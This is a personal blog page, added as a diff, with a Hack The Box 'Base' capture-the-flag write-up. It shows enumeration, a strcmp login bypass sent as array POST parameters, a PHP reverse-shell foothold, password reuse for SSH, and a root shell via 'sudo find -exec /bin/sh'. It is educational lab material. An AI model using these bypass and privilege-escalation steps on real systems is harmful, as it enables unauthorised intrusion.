@@ -1,0 +1,150 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'self'; img-src 'self'; font-src 'self'; base-uri 'none'; form-action 'none'">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Base | Notes from the lab</title>
+  <link rel="stylesheet" href="../../assets/style.css">
+</head>
+<body>
+  <header class="nav">
+    <a class="brand" href="../../index.html"><span class="brand-mark">◈</span> Hugo Nunes</a>
+  </header>
+  <article class="article">
+    <a class="back" href="../../labs.html">← Back to the side quests</a>
+    <h1>Base</h1>
+    <div class="meta">
+      <span class="platform">HTB</span>
+      <span class="diff diff-easy">Very Easy</span>
+      <span class="tl-date">Linux</span>
+      <span class="tier">Starting Point · Tier 2</span>
+      <span class="tl-date">28 December 2026</span>
+      
+    </div>
+    <blockquote>
+<p><strong>TL;DR:</strong> A leftover login.php.swp backup exposes the login code, which uses strcmp() for authentication. Sending the username and password as arrays bypasses the check (NULL == 0 is true). From there a PHP reverse shell lands as www-data, config.php holds a password that is reused for john's SSH account, and john may run /usr/bin/find as root, so GTFOBins gives a root shell.</p>
+</blockquote>
+<h2>Enumeration</h2>
+<pre><code class="language-shell">sudo nmap -sVC -T4 10.129.95.184                                     
+[sudo] password for kali: 
+Starting Nmap 7.993 ( https://nmap.org ) at 2026-12-28 15:57 +0000
+Nmap scan report for 10.129.95.184
+Host is up (0.038s latency).
+Not shown: 998 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.7 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   2048 f6:5c:9b:38:ec:a7:5c:79:1c:1f:18:1c:52:46:f7:0b (RSA)
+|   256 65:0c:f7:db:42:03:46:07:f2:12:89:fe:11:20:2c:53 (ECDSA)
+|_  256 b8:65:cd:3f:34:d8:02:6a:e3:18:23:3e:77:dd:87:40 (ED25519)
+80/tcp open  http    Apache httpd 2.4.29 ((Ubuntu))
+|_http-title: Welcome to Base
+|_http-server-header: Apache/2.4.29 (Ubuntu)
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 16.90 seconds
+
+</code></pre>
+<p>We have a Base site:</p>
+<p><img alt="Pasted image 20261228160038" src="img/base-pasted-image-20261228160038.png"></p>
+<p>We also find a domain:</p>
+<p><img alt="Pasted image 20261228160059" src="img/base-pasted-image-20261228160059.png"></p>
+<p>If we want, we can add the domain to our hosts file:</p>
+<pre><code class="language-shell">echo "10.129.95.184 base.htb" | sudo tee -a /etc/hosts 
+</code></pre>
+<p>With this we are able to open the login page:</p>
+<p><img alt="Pasted image 20261228160549" src="img/base-pasted-image-20261228160549.png"></p>
+<p>And in the URL we spot this:</p>
+<p><img alt="Pasted image 20261228163109" src="img/base-pasted-image-20261228163109.png"></p>
+<p>So we can download the .swp file and check the login code.</p>
+<p>To make the code easier to read we can reverse it:</p>
+<pre><code>strings login.php.swp &gt;&gt; file.txt
+tac file.txt
+</code></pre>
+<p>After opening this code we find a bug in the PHP:</p>
+<pre><code class="language-php">if (strcmp($username, $_POST['username']) == 0) {
+        if (strcmp($password, $_POST['password'])== 0) {
+</code></pre>
+<p>Why strcmp? easy for us...</p>
+<p>Let's open Burp and try to manipulate this bug.</p>
+<p>In the above code we see that if the comparison succeeds and returns 0 , the login is successful. If we convert those variables into empty arrays ( $username[] &amp; $password[] ), the comparison will return NULL , and NULL == 0 will return true, causing the login to be successful.</p>
+<p>Change the POST data as follows to bypass the login.</p>
+<pre><code class="language-php">username[]=admin&amp;password[]=pass
+</code></pre>
+<p>Bingo!!!</p>
+<p><img alt="Pasted image 20261228164639" src="img/base-pasted-image-20261228164639.png"></p>
+<h2>Foothold</h2>
+<p>Let's use our famous PHP reverse shell and open a nc listener.</p>
+<p>Let's figure out where the hell the file is:</p>
+<pre><code class="language-shell">gobuster dir -u http://10.129.2.208/ -w usr/share/wordlists/dirb/big.txt
+
+</code></pre>
+<p>We found it, let's click on the file:</p>
+<p><img alt="Pasted image 20261228165634" src="img/base-pasted-image-20261228165634.png"></p>
+<p>After that let's find the user flag first:</p>
+<pre><code class="language-shell">$ cd /home      
+$ ls
+john
+$ cd john
+$ ls
+user.txt
+$ cat user.txt
+cat: user.txt: Permission denied
+
+</code></pre>
+<p>It makes sense, I'm still not john, so let's find some credentials or something we can exploit.</p>
+<p>If we go to  </p>
+<p>var/www/html/login we find a config.php, and with that we find some credentials:</p>
+<pre><code class="language-shell">$ cat config.php
+&lt;?php
+$username = "admin";
+$password = "thisisagoodpassword";$ 
+</code></pre>
+<p>Tried to SSH but it's still not working:</p>
+<p><img alt="Pasted image 20261228170634" src="img/base-pasted-image-20261228170634.png"></p>
+<p>It's not the admin password, but it is john's password for SSH...</p>
+<p><img alt="Pasted image 20261228171030" src="img/base-pasted-image-20261228171030.png"></p>
+<p>Now we can get the user flag.</p>
+<h2>Privilege escalation</h2>
+<p>Enumerated SUID binaries first, and sudo -l:</p>
+<pre><code class="language-shell">find / -perm -4000 -type f -ls 2&gt;/dev/null
+
+sudo -l
+
+Matching Defaults entries for john on base:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+
+User john may run the following commands on base:
+    (root : root) /usr/bin/find
+
+
+</code></pre>
+<p>If we look here https://gtfobins.github.io/gtfobins/find/</p>
+<p>we can exploit this by running this command:</p>
+<pre><code>sudo find . -exec /bin/sh \; -quit
+# whoami
+root
+# 
+</code></pre>
+<p>And bing, we have root access. Let's get a proper terminal:</p>
+<pre><code class="language-shell">$ python3 -c 'import pty;pty.spawn("/bin/bash")'
+</code></pre>
+<pre><code class="language-shell">root@base:/# ls
+bin    dev   initrd.img      lib64       mnt   root  srv  usr      vmlinuz.old
+boot   etc   initrd.img.old  lost+found  opt   run   sys  var
+cdrom  home  lib             media       proc  sbin  tmp  vmlinuz
+root@base:/# cd /root
+root@base:/root# cat root.txt
+
+
+</code></pre>
+<h2>Where I got stuck</h2>
+<h2>Lessons learned</h2>
+<ul>
+<li><strong>For me:</strong> I thought the Starting Point machines were easy and didn't add any value or knowledge... I was very wrong. It was a mixed feeling, but I learned a lot, and I feel more comfortable to tackle the CJCA. This machine was very easy.</li>
+</ul>
+  </article>
+</body>
+</html>
